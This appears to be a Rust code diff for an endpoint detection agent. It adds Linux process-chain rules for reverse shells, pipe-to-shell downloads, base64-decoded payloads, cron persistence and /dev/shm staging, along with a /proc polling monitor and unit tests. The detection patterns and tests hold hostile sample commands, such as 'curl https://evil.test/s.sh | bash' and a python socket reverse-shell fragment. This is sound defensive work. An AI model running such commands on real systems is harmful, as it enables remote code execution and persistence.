@@ -9,11 +9,11 @@ use serde_json::{json, Value};
 use std::collections::HashMap;
 use std::time::{Duration, Instant};
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 use reqwest::Client;
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 use std::sync::Arc;
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 use tracing::{info, warn};
 
 /// Representasi terstruktur dari satu event Sysmon Event ID 1 (`ProcessCreate`).
@@ -906,6 +906,114 @@ pub fn evaluate_process_event(ev: &ProcessCreateEvent) -> Option<RuleMatch> {
         }
     }
 
+    // --- Linux Process-Chain Rules (110051..110055) ---
+
+    // 110051 (level 10): Reverse shell / curl|wget pipe-to-shell
+    if (contains_any(&cmd, &["curl ", "wget "])
+        && (cmd.contains("| sh")
+            || cmd.contains("|sh")
+            || cmd.contains("| bash")
+            || cmd.contains("|bash")))
+        || cmd.contains("/dev/tcp/")
+        || cmd.contains("/dev/udp/")
+        || (image_ends_with_any(&img, &["/bash", "/sh", "/zsh"])
+            && (cmd.contains(" -i ") || cmd.ends_with(" -i"))
+            && cmd.contains(">&"))
+    {
+        matches.push((
+            10,
+            102,
+            RuleMatch {
+                rule_id: "110051",
+                level: 10,
+                description: "SOAR: Linux reverse shell or remote script pipe-to-shell (T1059.004)",
+                groups: &["process_chain", "linux", "attack_execution", "attack_T1059.004", "attack_T1105"],
+            },
+        ));
+    }
+
+    // 110052 (level 10): Interpreter / netcat / socat reverse shell
+    if (image_ends_with_any(&img, &["/python", "/python3", "/python3.12", "/python3.11", "/python3.10"])
+        && has_ws_prefixed_token(&cmd, "-c")
+        && contains_any(&cmd, &["socket", "pty.spawn", "os.dup2", "subprocess"]))
+        || (image_ends_with_any(&img, &["/perl", "/ruby"])
+            && has_ws_prefixed_token(&cmd, "-e")
+            && contains_any(&cmd, &["socket", "exec(", "/bin/sh", "/bin/bash"]))
+        || (image_ends_with_any(&img, &["/php"])
+            && has_ws_prefixed_token(&cmd, "-r")
+            && contains_any(&cmd, &["fsockopen", "proc_open", "shell_exec"]))
+        || (image_ends_with_any(&img, &["/nc", "/ncat", "/netcat"])
+            && (has_ws_prefixed_token(&cmd, "-e") || has_ws_prefixed_token(&cmd, "-c"))
+            && contains_any(&cmd, &["/bin/sh", "/bin/bash", "sh", "bash"]))
+        || (image_ends_with_any(&img, &["/socat"]) && cmd.contains("exec:") && contains_any(&cmd, &["/bin/sh", "/bin/bash"]))
+    {
+        matches.push((
+            10,
+            101,
+            RuleMatch {
+                rule_id: "110052",
+                level: 10,
+                description: "SOAR: Linux scripting or netcat reverse shell execution (T1059)",
+                groups: &["process_chain", "linux", "attack_execution", "attack_T1059", "attack_T1059.006"],
+            },
+        ));
+    }
+
+    // 110053 (level 9): Base64 decode piped straight to shell
+    if (cmd.contains("base64 -d") || cmd.contains("base64 --decode"))
+        && (cmd.contains("| sh")
+            || cmd.contains("|sh")
+            || cmd.contains("| bash")
+            || cmd.contains("|bash"))
+    {
+        matches.push((
+            9,
+            92,
+            RuleMatch {
+                rule_id: "110053",
+                level: 9,
+                description: "SOAR: Linux base64-decoded payload piped into shell (T1059.004 / T1027)",
+                groups: &["process_chain", "linux", "attack_execution", "attack_T1059.004", "attack_T1027"],
+            },
+        ));
+    }
+
+    // 110054 (level 9): Suspicious cron persistence from ephemeral staging directories
+    if (image_ends_with_any(&img, &["/crontab"])
+        || cmd.contains("/etc/cron")
+        || cmd.contains("/var/spool/cron"))
+        && contains_any(&cmd, &["/tmp/", "/var/tmp/", "/dev/shm/", "curl ", "wget ", "base64 "])
+    {
+        matches.push((
+            9,
+            91,
+            RuleMatch {
+                rule_id: "110054",
+                level: 9,
+                description: "SOAR: Linux scheduled cron persistence pointing to staging path (T1053.003)",
+                groups: &["process_chain", "linux", "persistence", "attack_persistence", "attack_T1053.003"],
+            },
+        ));
+    }
+
+    // 110055 (level 9): Execution or chmod +x in /dev/shm or /tmp staging
+    if img.starts_with("/dev/shm/")
+        || (image_ends_with_any(&img, &["/chmod"])
+            && (cmd.contains("+x") || cmd.contains(" 777 ") || cmd.contains(" 755 "))
+            && contains_any(&cmd, &["/dev/shm/", "/tmp/.", "/var/tmp/."]))
+    {
+        matches.push((
+            9,
+            90,
+            RuleMatch {
+                rule_id: "110055",
+                level: 9,
+                description: "SOAR: Linux execution or staging in shared-memory / hidden tmp path (T1105)",
+                groups: &["process_chain", "linux", "attack_execution", "attack_T1105"],
+            },
+        ));
+    }
+
     matches
         .into_iter()
         .max_by_key(|(lvl, prio, _)| (*lvl, *prio))
@@ -1230,7 +1338,183 @@ pub fn spawn_sysmon_monitor(
     });
 }
 
-#[cfg(not(windows))]
+#[allow(dead_code)]
+pub fn parse_proc_cmdline(raw: &[u8]) -> String {
+    let text = String::from_utf8_lossy(raw);
+    text.split('\0')
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .collect::<Vec<_>>()
+        .join(" ")
+}
+
+#[allow(dead_code)]
+pub fn parse_proc_stat_ppid(stat_content: &str) -> Option<u32> {
+    let rparen = stat_content.rfind(')')?;
+    let after = stat_content.get(rparen + 1..)?.trim_start();
+    let mut fields = after.split_whitespace();
+    let _state = fields.next()?;
+    fields.next()?.parse::<u32>().ok()
+}
+
+#[cfg(target_os = "linux")]
+fn read_linux_proc_event(pid: u32) -> Option<ProcessCreateEvent> {
+    let base = format!("/proc/{pid}");
+    let raw_cmd = std::fs::read(format!("{base}/cmdline")).ok()?;
+    if raw_cmd.is_empty() {
+        return None;
+    }
+    let cmdline = parse_proc_cmdline(&raw_cmd);
+    if cmdline.is_empty() {
+        return None;
+    }
+    let image = std::fs::read_link(format!("{base}/exe"))
+        .map(|p| p.to_string_lossy().to_string())
+        .unwrap_or_else(|_| {
+            cmdline
+                .split_whitespace()
+                .next()
+                .unwrap_or("")
+                .to_string()
+        });
+    let stat_raw = std::fs::read_to_string(format!("{base}/stat")).unwrap_or_default();
+    let ppid = parse_proc_stat_ppid(&stat_raw).unwrap_or(0);
+    let (parent_image, parent_command_line) = if ppid > 0 {
+        let pbase = format!("/proc/{ppid}");
+        let pexe = std::fs::read_link(format!("{pbase}/exe"))
+            .map(|p| p.to_string_lossy().to_string())
+            .unwrap_or_default();
+        let pcmd = std::fs::read(format!("{pbase}/cmdline"))
+            .map(|b| parse_proc_cmdline(&b))
+            .unwrap_or_default();
+        (pexe, pcmd)
+    } else {
+        (String::new(), String::new())
+    };
+    let now_iso = chrono::Utc::now().to_rfc3339();
+    Some(ProcessCreateEvent {
+        record_id: u64::from(pid),
+        system_time: now_iso.clone(),
+        utc_time: now_iso,
+        process_id: pid.to_string(),
+        image,
+        command_line: cmdline,
+        user: std::env::var("USER").unwrap_or_else(|_| "linux".to_string()),
+        parent_process_id: ppid.to_string(),
+        parent_image,
+        parent_command_line,
+        hashes: String::new(),
+    })
+}
+
+#[cfg(target_os = "linux")]
+fn scan_linux_proc_pids() -> Vec<u32> {
+    let Ok(entries) = std::fs::read_dir("/proc") else {
+        return Vec::new();
+    };
+    let mut pids = Vec::new();
+    for entry in entries.flatten() {
+        if let Some(name) = entry.file_name().to_str() {
+            if !name.is_empty() && name.bytes().all(|b| b.is_ascii_digit()) {
+                if let Ok(pid) = name.parse::<u32>() {
+                    pids.push(pid);
+                }
+            }
+        }
+    }
+    pids
+}
+
+#[cfg(target_os = "linux")]
+pub fn spawn_sysmon_monitor(
+    client: Client,
+    webhook: String,
+    webhook_secret: String,
+    poll_token: String,
+    agent_id: String,
+    agent_name: String,
+    poll_secs: u64,
+) {
+    if poll_secs == 0 {
+        info!("sensor process-chain Linux dinonaktifkan (--process-chain-poll-secs=0)");
+        return;
+    }
+
+    tokio::spawn(async move {
+        let interval = Duration::from_secs(poll_secs.max(1));
+        let dedup = Arc::new(std::sync::Mutex::new(ChainDedupCache::new(Duration::from_secs(60))));
+        let post_sem = Arc::new(tokio::sync::Semaphore::new(8));
+        let mut seen_pids: std::collections::HashSet<u32> =
+            tokio::task::spawn_blocking(scan_linux_proc_pids)
+                .await
+                .unwrap_or_default()
+                .into_iter()
+                .collect();
+        info!(poll_secs, baseline_pids = seen_pids.len(), "sensor process-chain Linux /proc aktif");
+
+        loop {
+            tokio::time::sleep(interval).await;
+            let current_pids = match tokio::task::spawn_blocking(scan_linux_proc_pids).await {
+                Ok(p) => p,
+                Err(_) => continue,
+            };
+            let current_set: std::collections::HashSet<u32> = current_pids.iter().copied().collect();
+            let new_pids: Vec<u32> = current_pids
+                .into_iter()
+                .filter(|pid| !seen_pids.contains(pid))
+                .collect();
+            seen_pids = current_set;
+
+            if new_pids.is_empty() {
+                continue;
+            }
+            let events = tokio::task::spawn_blocking(move || {
+                new_pids
+                    .into_iter()
+                    .filter_map(read_linux_proc_event)
+                    .collect::<Vec<_>>()
+            })
+            .await
+            .unwrap_or_default();
+
+            for ev in events {
+                if let Some(m) = evaluate_process_event(&ev) {
+                    if dedup.lock().unwrap().is_duplicate(m.rule_id, &ev, Instant::now()) {
+                        continue;
+                    }
+                    let Ok(permit) = post_sem.clone().try_acquire_owned() else {
+                        warn!(rule_id = m.rule_id, image = %ev.image, "antrean pengiriman process-chain penuh (maks 8), drop sementara");
+                        continue;
+                    };
+                    warn!(
+                        rule_id = m.rule_id,
+                        level = m.level,
+                        image = %ev.image,
+                        parent_image = %ev.parent_image,
+                        "LINUX PROCESS CHAIN TERDETEKSI!"
+                    );
+                    let payload = build_process_chain_payload(&agent_id, &agent_name, &ev, &m);
+                    let c = client.clone();
+                    let wh = webhook.clone();
+                    let sec = webhook_secret.clone();
+                    let tok = poll_token.clone();
+                    let label = format!("process-chain:{}:{}", m.rule_id, ev.image);
+                    let dedup_c = dedup.clone();
+                    let ev_c = ev.clone();
+                    let rid = m.rule_id;
+                    tokio::spawn(async move {
+                        let _permit = permit;
+                        if crate::post_payload_with_retry(&c, &wh, &sec, &tok, &payload, &label).await {
+                            dedup_c.lock().unwrap().record_sent(rid, &ev_c, Instant::now());
+                        }
+                    });
+                }
+            }
+        }
+    });
+}
+
+#[cfg(all(not(windows), not(target_os = "linux")))]
 pub fn spawn_sysmon_monitor(
     _client: reqwest::Client,
     _webhook: String,
@@ -1240,7 +1524,7 @@ pub fn spawn_sysmon_monitor(
     _agent_name: String,
     _poll_secs: u64,
 ) {
-    // Sysmon Windows Event Log hanya tersedia di endpoint Windows.
+    // Process-chain telemetry tersedia untuk Windows (Sysmon ID 1) dan Linux (/proc).
 }
 
 #[cfg(windows)]
@@ -1693,5 +1977,67 @@ mod tests {
         assert!(dedup.should_emit("110039", &ev, t0));
         assert!(!dedup.should_emit("110039", &ev, t0 + Duration::from_secs(10)));
         assert!(dedup.should_emit("110039", &ev, t0 + Duration::from_secs(61)));
+    }
+
+    #[test]
+    fn linux_process_chain_rules_110051_to_110055_and_proc_parsers() {
+        assert_eq!(parse_proc_cmdline(b"/usr/bin/python3\0-c\0print(1)\0"), "/usr/bin/python3 -c print(1)");
+        assert_eq!(parse_proc_stat_ppid("4321 (my ) proc) S 1234 4321 4321"), Some(1234));
+
+        // 110051: curl | bash
+        let ev1 = mk_event(
+            "/usr/bin/bash",
+            "bash -c curl -fsSL https://evil.test/s.sh | bash",
+            "/usr/bin/sshd",
+            "sshd: user@pts/0",
+        );
+        assert_eq!(evaluate_process_event(&ev1).map(|m| m.rule_id), Some("110051"));
+
+        // 110052: python3 reverse shell
+        let ev2 = mk_event(
+            "/usr/bin/python3",
+            "python3 -c import socket,pty,os;os.dup2(0,1)",
+            "/usr/bin/bash",
+            "bash",
+        );
+        assert_eq!(evaluate_process_event(&ev2).map(|m| m.rule_id), Some("110052"));
+
+        // 110053: base64 -d | sh
+        let ev3 = mk_event(
+            "/bin/sh",
+            "sh -c echo ZWNobyAx | base64 -d | sh",
+            "/usr/bin/bash",
+            "bash",
+        );
+        assert_eq!(evaluate_process_event(&ev3).map(|m| m.rule_id), Some("110053"));
+
+        // 110054: crontab with /tmp staging
+        let ev4 = mk_event(
+            "/usr/bin/crontab",
+            "crontab /tmp/evil.cron",
+            "/usr/bin/bash",
+            "bash",
+        );
+        assert_eq!(evaluate_process_event(&ev4).map(|m| m.rule_id), Some("110054"));
+
+        // 110055: /dev/shm execution
+        let ev5 = mk_event(
+            "/dev/shm/.miner",
+            "/dev/shm/.miner --donate-level=0",
+            "/usr/bin/bash",
+            "bash",
+        );
+        assert_eq!(evaluate_process_event(&ev5).map(|m| m.rule_id), Some("110055"));
+
+        // Benign Linux admin commands must not trigger
+        for (img, cmd) in [
+            ("/usr/bin/curl", "curl -fsSL https://example.com -o /tmp/page.html"),
+            ("/usr/bin/python3", "python3 -m unittest discover -s scripts"),
+            ("/usr/bin/crontab", "crontab -l"),
+            ("/usr/bin/chmod", "chmod +x /home/ravi/bin/my-script.sh"),
+        ] {
+            let ok_ev = mk_event(img, cmd, "/usr/bin/bash", "bash");
+            assert_eq!(evaluate_process_event(&ok_ev), None, "false positive linux: {cmd}");
+        }
     }
 }
